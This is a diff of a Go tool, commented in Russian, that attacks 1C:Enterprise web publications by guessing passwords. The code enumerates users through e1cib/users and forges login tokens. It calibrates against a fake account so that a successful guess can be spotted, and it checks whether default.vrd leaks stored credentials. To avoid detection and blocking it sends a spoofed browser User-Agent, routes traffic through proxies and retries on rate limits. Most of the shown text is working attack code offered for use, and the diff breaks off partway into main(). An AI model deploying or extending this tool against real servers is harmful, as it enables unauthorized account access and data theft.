@@ -11,6 +11,7 @@ import (
 	"crypto/tls"
 	"encoding/base64"
 	"encoding/binary"
+	"encoding/hex"
 	"encoding/json"
 	"flag"
 	"fmt"
@@ -18,6 +19,7 @@ import (
 	"io"
 	"log"
 	"net/http"
+	"net/url"
 	"os"
 	"os/signal"
 	"regexp"
@@ -32,6 +34,8 @@ import (
 
 // FIXED_IV используется для AES-CBC (для совместимости с 1С)
 var FIXED_IV = []byte{157, 123, 154, 32, 105, 101, 187, 40, 6, 122, 72, 61, 178, 108, 113, 142}
+
+const defaultUA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36"
 
 // ANSI-цвета; отключаются когда вывод не в терминал или установлен NO_COLOR.
 var (
@@ -50,13 +54,13 @@ func init() {
 	}
 	fi, err := os.Stderr.Stat()
 	if err == nil && fi.Mode()&os.ModeCharDevice != 0 {
-		clReset  = "\033[0m"
-		clBold   = "\033[1m"
-		clGreen  = "\033[32m"
-		clCyan   = "\033[36m"
+		clReset = "\033[0m"
+		clBold = "\033[1m"
+		clGreen = "\033[32m"
+		clCyan = "\033[36m"
 		clYellow = "\033[33m"
-		clGray   = "\033[90m"
-		clRed    = "\033[31m"
+		clGray = "\033[90m"
+		clRed = "\033[31m"
 	}
 }
 
@@ -65,15 +69,115 @@ type job struct {
 	password string
 }
 
-// httpClient с поддержкой TLS 1.0+ и самоподписанных корпоративных сертификатов
-var httpClient = &http.Client{
-	Transport: &http.Transport{
+// ---------- HTTP ----------
+
+type httpConfig struct {
+	proxy   string
+	timeout time.Duration
+	retries int
+	ua      string
+}
+
+var httpClient *http.Client
+var httpCfg = httpConfig{timeout: 30 * time.Second, retries: 2, ua: defaultUA}
+
+func setupHTTP() error {
+	tr := &http.Transport{
 		TLSClientConfig: &tls.Config{
 			InsecureSkipVerify: true, //nolint: корпоративные серверы 1С используют самоподписанные сертификаты
 			MinVersion:         tls.VersionTLS10,
 		},
-	},
+		TLSHandshakeTimeout: 15 * time.Second,
+		MaxIdleConnsPerHost: 64,
+	}
+	if httpCfg.proxy != "" {
+		pu, err := url.Parse(httpCfg.proxy)
+		if err != nil {
+			return fmt.Errorf("некорректный URL прокси: %w", err)
+		}
+		if pu.Host == "" {
+			return fmt.Errorf("в URL прокси не указан хост: %s", httpCfg.proxy)
+		}
+		if strings.EqualFold(pu.Scheme, "socks5h") {
+			pu.Scheme = "socks5"
+		}
+		switch strings.ToLower(pu.Scheme) {
+		case "http", "https", "socks5":
+		default:
+			return fmt.Errorf("неподдерживаемая схема прокси %q (нужно http, https или socks5)", pu.Scheme)
+		}
+		tr.Proxy = http.ProxyURL(pu)
+	}
+	httpClient = &http.Client{Transport: tr, Timeout: httpCfg.timeout}
+	return nil
 }
+
+type httpResult struct {
+	Status   int
+	Header   http.Header
+	Body     []byte
+	FinalURL string
+	Err      string
+}
+
+// doRequest выполняет запрос с ретраями на сетевых ошибках и 429/5xx.
+// Возвращает последний результат; текст ошибки — в поле Err.
+func doRequest(method, rawurl string, body []byte, contentType string, headers map[string]string) httpResult {
+	attempts := httpCfg.retries + 1
+	if attempts < 1 {
+		attempts = 1
+	}
+	var last httpResult
+	for attempt := 0; attempt < attempts; attempt++ {
+		if attempt > 0 {
+			wait := time.Duration(attempt) * 700 * time.Millisecond
+			if last.Status == http.StatusTooManyRequests || last.Status >= 500 {
+				wait = time.Duration(attempt) * 2 * time.Second
+			}
+			time.Sleep(wait)
+		}
+		var rd io.Reader
+		if body != nil {
+			rd = bytes.NewReader(body)
+		}
+		req, err := http.NewRequest(method, rawurl, rd)
+		if err != nil {
+			return httpResult{Err: err.Error()}
+		}
+		req.Header.Set("User-Agent", httpCfg.ua)
+		req.Header.Set("Accept", "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8")
+		if contentType != "" {
+			req.Header.Set("Content-Type", contentType)
+		}
+		for k, v := range headers {
+			req.Header.Set(k, v)
+		}
+		resp, err := httpClient.Do(req)
+		if err != nil {
+			last = httpResult{Err: err.Error()}
+			continue
+		}
+		data, rerr := io.ReadAll(io.LimitReader(resp.Body, 4<<20))
+		resp.Body.Close()
+		if rerr != nil {
+			last = httpResult{Status: resp.StatusCode, Header: resp.Header, Err: rerr.Error()}
+			continue
+		}
+		last = httpResult{
+			Status:   resp.StatusCode,
+			Header:   resp.Header,
+			Body:     data,
+			FinalURL: resp.Request.URL.String(),
+		}
+		if resp.StatusCode == 429 || resp.StatusCode == 502 || resp.StatusCode == 503 || resp.StatusCode == 504 {
+			continue
+		}
+		return last
+	}
+	return last
+}
+
+// ---------- Токен 1С ----------
 
 // pad выполняет PKCS#7 padding.
 func pad(data []byte, blockSize int) []byte {
@@ -129,71 +233,589 @@ func generateAuthToken(password, username string) (string, error) {
 	return base64.StdEncoding.EncodeToString(token), nil
 }
 
-// getVersion получает версию информационной базы.
-func getVersion(baseURL string) (string, error) {
-	resp, err := httpClient.Get(baseURL + "/")
-	if err != nil {
-		return "", err
+// ---------- Определение версии, локали, конечных точек ----------
+
+var (
+	verNum          = `(8\.[0-9]+\.[0-9]+\.[0-9]{2,5})`
+	reVersionVar    = regexp.MustCompile(`(?i)\b(?:var|let|const)?\s*version\s*=\s*["']` + verNum + `["']`)
+	reVersionSysver = regexp.MustCompile(`(?i)\bsysver\s*=\s*["']?` + verNum)
+	reVersionKV     = regexp.MustCompile(`(?i)["']?version["']?\s*[:=]\s*["']?` + verNum)
+	reVersionBare   = regexp.MustCompile(`\b` + verNum + `\b`)
+	reLocaleCtx     = regexp.MustCompile(`(?i)(?:vl=|(?:href|src|action)\s*=\s*["'](?:[^"']*/)?|["'])([a-z]{2}_[a-z]{2})(?:/|["'?&#\s]|$)`)
+	reLocalePath    = regexp.MustCompile(`(?i)/([a-z]{2}_[a-z]{2})/(?:e1cib|authform|mainform)`)
+	reVersionStrict = regexp.MustCompile(`^[0-9]+(\.[0-9]+)+$`)
+	reLocaleStrict  = regexp.MustCompile(`^[a-z]{2}_[A-Z]{2}$`)
+	reErrorBody     = regexp.MustCompile(`(?i)(неверн|неправильн|ошибка\s+аутентификации|ошибка\s+входа|invalid\s+(password|credential|login|user)|incorrect\s+(password|login|user)|authentication\s+failed|login\s+failed|wrong\s+password|access\s+denied|заблокирован|превышено\s+число|too\s+many)`)
+	reNoLicense     = regexp.MustCompile(`(?i)(лиценз|license)`)
+	reVrdCreds      = regexp.MustCompile(`(?i)\b(?:Usr|Pwd)\s*=`)
+)
+
+func findVersion(body string) (string, string) {
+	if m := reVersionVar.FindStringSubmatch(body); len(m) > 1 {
+		return m[1], "var version"
 	}
-	defer resp.Body.Close()
-	body, err := io.ReadAll(resp.Body)
-	if err != nil {
-		return "", err
+	if m := reVersionSysver.FindStringSubmatch(body); len(m) > 1 {
+		return m[1], "sysver"
 	}
-	re := regexp.MustCompile(`var VERSION = "([0-9.]+)"`)
-	if m := re.FindSubmatch(body); len(m) >= 2 {
-		return string(m[1]), nil
+	if m := reVersionKV.FindStringSubmatch(body); len(m) > 1 {
+		return m[1], "version"
 	}
-	return "", fmt.Errorf("версия не найдена в ответе сервера")
+	if m := reVersionBare.FindStringSubmatch(body); len(m) > 1 {
+		return m[1], "8.x.x.x"
+	}
+	return "", ""
 }
 
-// authenticate отправляет токен на сервер и возвращает результат.
-func authenticate(baseURL, version, credentials string) (bool, error) {
-	data, _ := json.Marshal(map[string]string{"cred": credentials})
-	resp, err := httpClient.Post(
-		fmt.Sprintf("%s/e1cib/login?version=%s", baseURL, version),
-		"application/json",
-		bytes.NewReader(data),
-	)
-	if err != nil {
-		return false, err
+func normalizeLocale(s string) string {
+	parts := strings.Split(strings.ToLower(strings.TrimSpace(s)), "_")
+	if len(parts) != 2 || len(parts[0]) != 2 || len(parts[1]) != 2 {
+		return ""
 	}
-	defer resp.Body.Close()
-	return resp.StatusCode == 200, nil
-}
-
-// fetchUsers получает список пользователей информационной базы.
-func fetchUsers(baseURL string) ([]string, error) {
-	resp, err := httpClient.Get(baseURL + "/e1cib/users")
-	if err != nil {
-		return nil, err
-	}
-	defer resp.Body.Close()
-	body, err := io.ReadAll(resp.Body)
-	if err != nil {
-		return nil, err
-	}
-	var users []string
-	for _, u := range strings.Split(string(body), "\r\n") {
-		if u = strings.TrimSpace(u); u != "" {
-			users = append(users, u)
+	for _, p := range parts {
+		for _, r := range p {
+			if r < 'a' || r > 'z' {
+				return ""
+			}
 		}
 	}
-	return users, nil
+	return parts[0] + "_" + strings.ToUpper(parts[1])
 }
 
-// checkCredentials генерирует токен и проверяет учетные данные.
-func checkCredentials(baseURL, version, username, password string) bool {
-	token, err := generateAuthToken(password, username)
-	if err != nil {
-		return false
-	}
-	ok, err := authenticate(baseURL, version, token)
-	if err != nil {
-		return false
-	}
-	return ok
+func isLocaleSegment(s string) bool {
+	return normalizeLocale(s) != ""
 }
+
+func findLocales(body string) []string {
+	var out []string
+	seen := map[string]bool{}
+	collect := func(re *regexp.Regexp) {
+		for _, m := range re.FindAllStringSubmatch(body, -1) {
+			if len(m) < 2 {
+				continue
+			}
+			l := normalizeLocale(m[1])
+			if l != "" && !seen[l] {
+				seen[l] = true
+				out = append(out, l)
+			}
+		}
+	}
+	collect(reLocalePath)
+	collect(reLocaleCtx)
+	return out
+}
+
+// normalizeURL приводит URL публикации к каноническому виду:
+// убирает хвостовой слэш, /index.html, /e1cib/..., якорь и query,
+// и отдельно возвращает корень публикации (без сегмента локали, если он есть).
+func normalizeURL(raw string) (given, root, localeIn string, err error) {
+	s := strings.TrimSpace(raw)
+	if s == "" {
+		return "", "", "", fmt.Errorf("пустой URL")
+	}
+	if !strings.Contains(s, "://") {
+		s = "https://" + s
+	}
+	u, perr := url.Parse(s)
+	if perr != nil {
+		return "", "", "", fmt.Errorf("некорректный URL: %w", perr)
+	}
+	if u.Host == "" {
+		return "", "", "", fmt.Errorf("в URL не указан хост")
+	}
+	if u.Scheme != "http" && u.Scheme != "https" {
+		return "", "", "", fmt.Errorf("поддерживаются только http/https, получено %q", u.Scheme)
+	}
+	u.Fragment = ""
+	u.RawQuery = ""
+	p := strings.TrimRight(u.Path, "/")
+	low := strings.ToLower(p)
+	for _, suf := range []string{"/index.html", "/index.htm", "/default.htm", "/authform.html", "/mainform.html"} {
+		if strings.HasSuffix(low, suf) {
+			p = p[:len(p)-len(suf)]
+			break
+		}
+	}
+	if i := strings.Index(strings.ToLower(p), "/e1cib"); i >= 0 {
+		p = p[:i]
+	}
+	p = strings.TrimRight(p, "/")
+	var segs []string
+	if p != "" {
+		segs = strings.Split(strings.Trim(p, "/"), "/")
+	}
+	rootSegs := segs
+	if len(segs) > 0 && isLocaleSegment(segs[len(segs)-1]) {
+		localeIn = normalizeLocale(segs[len(segs)-1])
+		rootSegs = segs[:len(segs)-1]
+	}
+	host := u.Scheme + "://" + u.Host
+	return host + joinSegs(segs), host + joinSegs(rootSegs), localeIn, nil
+}
+
+func joinSegs(segs []string) string {
+	if len(segs) == 0 {
+		return ""
+	}
+	return "/" + strings.Join(segs, "/")
+}
+
+func lastSegment(raw string) string {
+	u, err := url.Parse(raw)
+	if err != nil {
+		return ""
+	}
+	p := strings.TrimRight(u.Path, "/")
+	if i := strings.LastIndex(p, "/"); i >= 0 {
+		return p[i+1:]
+	}
+	return p
+}
+
+type probeResult struct {
+	URL         string
+	Status      int
+	FinalURL    string
+	ContentType string
+	Size        int
+	Body        string
+	Err         string
+}
+
+func probePage(u string) probeResult {
+	r := doRequest("GET", u, nil, "", nil)
+	ct := ""
+	if r.Header != nil {
+		ct = r.Header.Get("Content-Type")
+	}
+	return probeResult{
+		URL:         u,
+		Status:      r.Status,
+		FinalURL:    r.FinalURL,
+		ContentType: ct,
+		Size:        len(r.Body),
+		Body:        string(r.Body),
+		Err:         r.Err,
+	}
+}
+
+type discovery struct {
+	GivenURL        string
+	RootURL         string
+	Version         string
+	VersionFrom     string
+	Locale          string
+	LocaleFrom      string
+	Locales         []string
+	Probes          []probeResult
+	DefaultVRD      bool
+	LoginCandidates []string
+	UsersCandidates []string
+	Notes           []string
+}
+
+func (d *discovery) addNote(format string, args ...any) {
+	s := fmt.Sprintf(format, args...)
+	for _, n := range d.Notes {
+		if n == s {
+			return
+		}
+	}
+	d.Notes = append(d.Notes, s)
+}
+
+func (d *discovery) addLocale(l string) {
+	l = normalizeLocale(l)
+	if l == "" {
+		return
+	}
+	for _, x := range d.Locales {
+		if strings.EqualFold(x, l) {
+			return
+		}
+	}
+	d.Locales = append(d.Locales, l)
+}
+
+func (d *discovery) candidateLocales() []string {
+	var out []string
+	add := func(l string) {
+		l = normalizeLocale(l)
+		if l == "" {
+			return
+		}
+		for _, x := range out {
+			if strings.EqualFold(x, l) {
+				return
+			}
+		}
+		out = append(out, l)
+	}
+	if d.Locale != "" {
+		add(d.Locale)
+	}
+	for _, l := range d.Locales {
+		add(l)
+	}
+	add("ru_RU")
+	add("en_US")
+	return out
+}
+
+func buildEndpointCandidates(kind, given, root string, d *discovery) []string {
+	var out []string
+	add := func(u string) {
+		if u == "" {
+			return
+		}
+		for _, x := range out {
+			if x == u {
+				return
+			}
+		}
+		out = append(out, u)
+	}
+	locales := d.candidateLocales()
+	bases := []string{given}
+	if root != given {
+		bases = append(bases, root)
+	}
+	for _, b := range bases {
+		if isLocaleSegment(lastSegment(b)) {
+			add(b + "/e1cib/" + kind)
+			continue
+		}
+		for _, l := range locales {
+			add(b + "/" + l + "/e1cib/" + kind)
+		}
+		add(b + "/e1cib/" + kind)
+	}
+	return out
+}
+
+// discover ищет версию 1С, локаль публикации и рабочие URL e1cib/*.
+func discover(given, root, localeIn string) *discovery {
+	d := &discovery{GivenURL: given, RootURL: root}
+	if localeIn != "" {
+		d.Locale = localeIn
+		d.LocaleFrom = "из URL"
+		d.addLocale(localeIn)
+	}
+
+	looksLike1C := func(body string) bool {
+		low := strings.ToLower(body)
+		return strings.Contains(low, "e1cib") || strings.Contains(low, "v8.1c.ru") ||
+			strings.Contains(low, "authform") || strings.Contains(low, "mainform") ||
+			strings.Contains(low, "1cv8") || strings.Contains(low, "1с")
+	}
+
+	probe := func(u string) probeResult {
+		pr := probePage(u)
+		d.Probes = append(d.Probes, pr)
+		if pr.Err != "" {
+			return pr
+		}
+		if pr.Status == 401 || pr.Status == 403 {
+			d.addNote("%s вернул HTTP %d — корень закрыт авторизацией веб-сервера (Basic) или WAF", u, pr.Status)
+			return pr
+		}
+		if pr.Status != 200 {
+			return pr
+		}
+		low := strings.ToLower(pr.Body)
+		if strings.Contains(low, "just a moment") || strings.Contains(low, "captcha") ||
+			strings.Contains(low, "cf-browser-verification") || strings.Contains(low, "challenge-platform") {
+			d.addNote("%s: ответ похож на страницу защиты/WAF (captcha/challenge), а не на 1С", u)
+			return pr
+		}
+		for _, l := range findLocales(pr.Body) {
+			d.addLocale(l)
+			if d.Locale == "" {
+				d.Locale = l
+				d.LocaleFrom = "со страницы " + u
+			}
+		}
+		if v, how := findVersion(pr.Body); v != "" {
+			if d.Version == "" {
+				d.Version = v
+				d.VersionFrom = fmt.Sprintf("%s (%s)", u, how)
+			}
+		}
+		return pr
+	}
+
+	roots := []string{root}
+	if given != root {
+		roots = append(roots, given)
+	}
+
+	// 1) Корень публикации (и URL как его дал пользователь, если он содержит локаль).
+	for _, r := range roots {
+		pr := probe(r + "/")
+		if pr.Err == "" && pr.Status == 200 && !looksLike1C(pr.Body) {
+			ct := pr.ContentType
+			if ct == "" {
+				ct = "без Content-Type"
+			}
+			d.addNote("%s/ вернул HTTP 200 (%s), но в ответе нет признаков 1С (e1cib, v8.1c.ru, authform) — возможно, это другой сайт/страница входа", r, ct)
+		}
+		if d.Version != "" {
+			break
+		}
+	}
+
+	// 2) Если версии нет на корне — пробуем страницы входа и локали.
+	if d.Version == "" {
+		var extra []string
+		seen := map[string]bool{}
+		addExtra := func(u string) {
+			if u == "" || seen[u] {
+				return
+			}
+			seen[u] = true
+			extra = append(extra, u)
+		}
+		for _, r := range roots {
+			addExtra(r + "/authform.html")
+			addExtra(r + "/mainform.html")
+			for _, l := range d.candidateLocales() {
+				addExtra(r + "/" + l + "/")
+			}
+		}
+		for _, u := range extra {
+			probe(u)
+			if d.Version != "" {
+				break
+			}
+		}
+	}
+
+	// 3) Локаль не нашли, но версия есть — проверим стандартные языковые разделы.
+	if d.Version != "" && d.Locale == "" {
+		for _, l := range []string{"ru_RU", "en_US"} {
+			u := root + "/" + l + "/"
+			pr := probe(u)
+			if pr.Err == "" && pr.Status == 200 && looksLike1C(pr.Body) {
+				d.Locale = l
+				d.LocaleFrom = "доступен раздел " + u
+				d.addLocale(l)
+				break
+			}
+		}
+	}
+
+	// 4) default.vrd (иногда отдаётся без авторизации).
+	if r := doRequest("GET", root+"/default.vrd", nil, "", nil); r.Err == "" && r.Status == 200 && strings.Contains(string(r.Body), "<point") {
+		d.DefaultVRD = true
+		d.addNote("default.vrd доступен без авторизации (%s/default.vrd) — возможна утечка параметров публикации", root)
+		if reVrdCreds.Match(r.Body) {
+			d.addNote("в default.vrd указаны Usr=/Pwd= информационной базы")
+		}
+	}
+
+	d.LoginCandidates = buildEndpointCandidates("login", given, root, d)
+	d.UsersCandidates = buildEndpointCandidates("users", given, root, d)
+	return d
+}
+
+// ---------- Пользователи ----------
+
+func parseUsers(body string) []string {
+	text := strings.ReplaceAll(body, "\r\n", "\n")
+	text = strings.ReplaceAll(text, "\r", "\n")
+	var users []string
+	seen := map[string]bool{}
+	for _, line := range strings.Split(text, "\n") {
+		line = strings.TrimSpace(line)
+		if line == "" || seen[line] {
+			continue
+		}
+		seen[line] = true
+		users = append(users, line)
+	}
+	return users
+}
+
+// fetchUsers пробует кандидатов URL списка пользователей и возвращает первый рабочий.
+func fetchUsers(d *discovery) (users []string, usedURL string, err error) {
+	var errs []string
+	for _, u := range d.UsersCandidates {
+		r := doRequest("GET", u, nil, "", nil)
+		if r.Err != "" {
+			errs = append(errs, fmt.Sprintf("%s: %s", u, r.Err))
+			continue
+		}
+		if r.Status != 200 {
+			errs = append(errs, fmt.Sprintf("%s: HTTP %d", u, r.Status))
+			continue
+		}
+		low := strings.ToLower(string(r.Body))
+		if strings.Contains(low, "<html") || strings.Contains(low, "<!doctype") {
+			errs = append(errs, fmt.Sprintf("%s: HTTP 200, но вернулся HTML вместо списка", u))
+			continue
+		}
+		parsed := parseUsers(string(r.Body))
+		if len(parsed) == 0 {
+			errs = append(errs, fmt.Sprintf("%s: пустой список", u))
+			continue
+		}
+		return parsed, u, nil
+	}
+	return nil, "", fmt.Errorf("рабочий URL не найден (%s)", strings.Join(errs, "; "))
+}
+
+// ---------- Логин ----------
+
+func loginAttempt(loginURL, version, locale, token string) httpResult {
+	u := loginURL + "?version=" + url.QueryEscape(version)
+	if locale != "" {
+		u += "&vl=" + url.QueryEscape(locale)
+	}
+	payload, _ := json.Marshal(map[string]string{"cred": token})
+	return doRequest("POST", u, payload, "application/json", nil)
+}
+
+type respSig struct {
+	Status   int
+	BodyHash string
+	Cookies  string
+}
+
+func bodyFingerprint(b []byte) string {
+	s := strings.ToLower(string(bytes.TrimSpace(b)))
+	var sb strings.Builder
+	for _, r := range s {
+		if (r >= '0' && r <= '9') || unicode.IsSpace(r) {
+			continue
+		}
+		sb.WriteRune(r)
+	}
+	h := sha256.Sum256([]byte(sb.String()))
+	return hex.EncodeToString(h[:8])
+}
+
+func makeSig(r httpResult) respSig {
+	var names []string
+	if r.Header != nil {
+		for _, c := range r.Header.Values("Set-Cookie") {
+			if i := strings.Index(c, "="); i > 0 {
+				names = append(names, strings.TrimSpace(c[:i]))
+			}
+		}
+	}
+	sort.Strings(names)
+	return respSig{
+		Status:   r.Status,
+		BodyHash: bodyFingerprint(r.Body),
+		Cookies:  strings.Join(names, ","),
+	}
+}
+
+func looksLikeHTML(r httpResult) bool {
+	if r.Header != nil {
+		if strings.Contains(strings.ToLower(r.Header.Get("Content-Type")), "text/html") {
+			return true
+		}
+	}
+	b := bytes.ToLower(bytes.TrimSpace(r.Body))
+	n := len(b)
+	if n > 200 {
+		n = 200
+	}
+	head := b[:n]
+	return bytes.HasPrefix(head, []byte("<!doctype html")) || bytes.Contains(head, []byte("<html"))
+}
+
+type calibration struct {
+	LoginURL    string
+	Baseline    respSig
+	HasBaseline bool
+	Warning     string
+}
+
+func calibrate(d *discovery, version, locale string) (calibration, error) {
+	var cal calibration
+	rnd := make([]byte, 12)
+	if _, err := rand.Read(rnd); err != nil {
+		return cal, err
+	}
+	fakeUser := "wb1c_probe_" + hex.EncodeToString(rnd[:4])
+	fakePass := "wb1c_probe_" + hex.EncodeToString(rnd[4:8])
+	token, err := generateAuthToken(fakePass, fakeUser)
+	if err != nil {
+		return cal, err
+	}
+	var firstResp *httpResult
+	var firstURL string
+	var errs []string
+	for _, cand := range d.LoginCandidates {
+		r := loginAttempt(cand, version, locale, token)
+		if r.Err != "" {
+			errs = append(errs, fmt.Sprintf("%s: %s", cand, r.Err))
+			continue
+		}
+		if firstResp == nil {
+			copyR := r
+			firstResp = &copyR
+			firstURL = cand
+		}
+		if r.Status == 404 || r.Status == 405 || r.Status == 301 || r.Status == 302 {
+			errs = append(errs, fmt.Sprintf("%s: HTTP %d", cand, r.Status))
+			continue
+		}
+		if r.Status == 200 && looksLikeHTML(r) {
+			errs = append(errs, fmt.Sprintf("%s: HTTP 200, HTML-страница (не похоже на API входа)", cand))
+			continue
+		}
+		cal.LoginURL = cand
+		cal.Baseline = makeSig(r)
+		cal.HasBaseline = true
+		return cal, nil
+	}
+	if firstResp == nil {
+		return cal, fmt.Errorf("не удалось подключиться ни к одному URL входа (%s): %s",
+			strings.Join(d.LoginCandidates, ", "), strings.Join(errs, "; "))
+	}
+	cal.LoginURL = firstURL
+	cal.Baseline = makeSig(*firstResp)
+	cal.HasBaseline = true
+	cal.Warning = "ни один кандидат URL входа не дал ожидаемого ответа (" + strings.Join(errs, "; ") + "); используется " + firstURL
+	return cal, nil
+}
+
+func isLoginSuccess(r httpResult, cal calibration) bool {
+	if r.Err != "" || r.Status != 200 {
+		return false
+	}
+	if cal.HasBaseline {
+		sig := makeSig(r)
+		if sig == cal.Baseline {
+			return false
+		}
+		if cal.Baseline.Status == 200 && reErrorBody.Match(r.Body) {
+			return false
+		}
+		return true
+	}
+	return !reErrorBody.Match(r.Body)
+}
+
+// logout завершает сессию, чтобы не занимать лицензию 1С (best-effort).
+func logout(loginURL string, r httpResult) {
+	if !strings.HasSuffix(loginURL, "/login") {
+		return
+	}
+	lo := strings.TrimSuffix(loginURL, "/login") + "/logout"
+	headers := map[string]string{}
+	if r.Header != nil {
+		if sc := r.Header.Values("Set-Cookie"); len(sc) > 0 {
+			headers["Cookie"] = strings.Split(sc[0], ";")[0]
+		}
+	}
+	doRequest("POST", lo, []byte(`{"root":{}}`), "application/json", headers)
+}
+
+// ---------- UTF-16 / файлы ----------
 
 // decodeUTF16LE декодирует байты UTF-16 LE в строку.
 func decodeUTF16LE(b []byte) string {
@@ -294,12 +916,10 @@ func countFileLines(filename string) int {
 	}
 	defer f.Close()
 
-	// Читаем начало для определения кодировки
 	header := make([]byte, 200)
 	n, _ := f.Read(header)
 	header = header[:n]
 
-	// Любая специальная кодировка — грузим полностью через loadLinesFromFile
 	needsFull := bytes.HasPrefix(header, []byte{0xEF, 0xBB, 0xBF}) ||
 		bytes.HasPrefix(header, []byte{0xFF, 0xFE}) ||
 		bytes.HasPrefix(header, []byte{0xFE, 0xFF}) ||
@@ -313,7 +933,6 @@ func countFileLines(filename string) int {
 		return len(lines)
 	}
 
-	// UTF-8 plain: стримим с той же фильтрацией что parseLines
 	if _, err := f.Seek(0, io.SeekStart); err != nil {
 		return 0
 	}
@@ -406,6 +1025,8 @@ func uniqueStringsSorted(input []string) []string {
 	return result
 }
 
+// ---------- Вывод ----------
+
 // makeProgressBar возвращает цветной ASCII прогресс-бар.
 func makeProgressBar(done, total int64, width int) string {
 	if total == 0 {
@@ -440,18 +1061,127 @@ func formatETA(d time.Duration) string {
 	return fmt.Sprintf("%ds", s)
 }
 
-func main() {
-	// Извлекаем URL из аргументов ДО flag.Parse() — это позволяет флагам стоять в любом месте,
-	// до или после URL (Go's flag.Parse останавливается на первом non-flag аргументе).
-	var baseURL string
-	filtered := []string{os.Args[0]}
-	for _, arg := range os.Args[1:] {
-		if (strings.HasPrefix(arg, "http://") || strings.HasPrefix(arg, "https://")) && baseURL == "" {
-			baseURL = arg
-		} else {
-			filtered = append(filtered, arg)
+func printProbes(d *discovery) {
+	for _, p := range d.Probes {
+		if p.Err != "" {
+			fmt.Fprintf(os.Stderr, "  %s[ERR]%s %s — %s\n", clRed, clReset, p.URL, p.Err)
+			continue
+		}
+		color := clGreen
+		if p.Status >= 400 {
+			color = clRed
+		} else if p.Status >= 300 {
+			color = clYellow
+		}
+		ct := p.ContentType
+		if ct == "" {
+			ct = "-"
+		}
+		extra := ""
+		if p.FinalURL != "" && p.FinalURL != p.URL {
+			extra += " -> " + p.FinalURL
+		}
+		fmt.Fprintf(os.Stderr, "  %s[%d]%s %s  %s(%s, %d байт)%s%s\n",
+			color, p.Status, clReset, p.URL, clGray, ct, p.Size, clReset, extra)
+	}
+}
+
+func printDiscovery(d *discovery) {
+	fmt.Fprintf(os.Stderr, "\n%sДиагностика публикации 1С%s\n", clBold, clReset)
+	fmt.Fprintf(os.Stderr, "  %sURL:%s        %s\n", clBold, clReset, d.GivenURL)
+	fmt.Fprintf(os.Stderr, "  %sКорень:%s     %s\n", clBold, clReset, d.RootURL)
+	if d.Version != "" {
+		fmt.Fprintf(os.Stderr, "  %sВерсия:%s     %s%s%s  %s(%s)%s\n", clBold, clReset, clGreen+clBold, d.Version, clReset, clGray, d.VersionFrom, clReset)
+	} else {
+		fmt.Fprintf(os.Stderr, "  %sВерсия:%s     %sне найдена%s\n", clBold, clReset, clRed+clBold, clReset)
+	}
+	if d.Locale != "" {
+		fmt.Fprintf(os.Stderr, "  %sЛокаль:%s     %s  %s(%s)%s\n", clBold, clReset, d.Locale, clGray, d.LocaleFrom, clReset)
+	} else {
+		fmt.Fprintf(os.Stderr, "  %sЛокаль:%s     %sне определена%s (будут проверены ru_RU, en_US)\n", clBold, clReset, clGray, clReset)
+	}
+	fmt.Fprintf(os.Stderr, "  %sdefault.vrd:%s %v\n", clBold, clReset, d.DefaultVRD)
+	fmt.Fprintf(os.Stderr, "\n  %sОтветы сервера:%s\n", clBold, clReset)
+	printProbes(d)
+	fmt.Fprintf(os.Stderr, "\n  %sКандидаты URL входа:%s\n", clBold, clReset)
+	for _, u := range d.LoginCandidates {
+		fmt.Fprintf(os.Stderr, "    %s\n", u)
+	}
+	fmt.Fprintf(os.Stderr, "\n  %sКандидаты URL списка пользователей:%s\n", clBold, clReset)
+	for _, u := range d.UsersCandidates {
+		fmt.Fprintf(os.Stderr, "    %s\n", u)
+	}
+	if len(d.Notes) > 0 {
+		fmt.Fprintf(os.Stderr, "\n  %sЗаметки:%s\n", clBold, clReset)
+		for _, n := range d.Notes {
+			fmt.Fprintf(os.Stderr, "    %s- %s%s\n", clYellow, n, clReset)
 		}
 	}
+}
+
+func printVersionFailure(rawURL string, d *discovery) {
+	fmt.Fprintf(os.Stderr, "\n%sНе удалось определить версию 1С.%s\n", clRed+clBold, clReset)
+	fmt.Fprintf(os.Stderr, "URL: %s\n", rawURL)
+	fmt.Fprintf(os.Stderr, "Проверенные адреса:\n")
+	printProbes(d)
+	if len(d.Notes) > 0 {
+		fmt.Fprintf(os.Stderr, "\nЗаметки:\n")
+		for _, n := range d.Notes {
+			fmt.Fprintf(os.Stderr, "  - %s\n", n)
+		}
+	}
+	fmt.Fprintf(os.Stderr, "\nВозможные причины и решения:\n")
+	fmt.Fprintf(os.Stderr, "  1) Версия не отдаётся в HTML (кастомная/SSO-страница входа, WAF, неверный путь). Укажите версию вручную: -V 8.3.xx.xxxx\n")
+	fmt.Fprintf(os.Stderr, "  2) Проверьте URL публикации: обычно https://host/<имя_публикации> (без /e1cib/..., без /index.html)\n")
+	fmt.Fprintf(os.Stderr, "  3) Запустите с -probe — покажет коды ответов, редиректы, локаль и кандидатов URL входа/пользователей\n")
+	fmt.Fprintf(os.Stderr, "  4) Если вход выполняется через OIDC/SSO, парольный вход e1cib/login может быть отключён в default.vrd\n\n")
+}
+
+// ---------- Разбор аргументов ----------
+
+// extractTarget вынимает URL из любой позиции (флаги Go останавливаются на первом non-flag),
+// корректно пропуская значения флагов (например -proxy http://...).
+func extractTarget(args []string) (baseURL string, filtered []string) {
+	valueFlags := map[string]bool{
+		"u": true, "U": true, "p": true, "P": true, "o": true, "V": true,
+		"locale": true, "proxy": true, "ua": true, "t": true, "delay": true,
+		"timeout": true, "retries": true,
+	}
+	filtered = []string{os.Args[0]}
+	for i := 0; i < len(args); i++ {
+		a := args[i]
+		if strings.HasPrefix(a, "-") && a != "-" {
+			filtered = append(filtered, a)
+			name := strings.TrimLeft(a, "-")
+			if strings.Contains(name, "=") {
+				continue
+			}
+			if valueFlags[name] && i+1 < len(args) {
+				i++
+				filtered = append(filtered, args[i])
+			}
+			continue
+		}
+		if baseURL == "" {
+			baseURL = a
+			continue
+		}
+		filtered = append(filtered, a)
+	}
+	return baseURL, filtered
+}
+
+type runStats struct {
+	tried   atomic.Int64
+	hits    atomic.Int64
+	netErr  atomic.Int64
+	http429 atomic.Int64
+	http403 atomic.Int64
+	noLic   atomic.Bool
+}
+
+func main() {
+	baseURLArg, filtered := extractTarget(os.Args[1:])
 	os.Args = filtered
 
 	userFlag := flag.String("u", "", "Имя пользователя для проверки пароля")
@@ -463,6 +1193,28 @@ func main() {
 	verboseFlag := flag.Bool("v", false, "Выводить все попытки, включая неудачные")
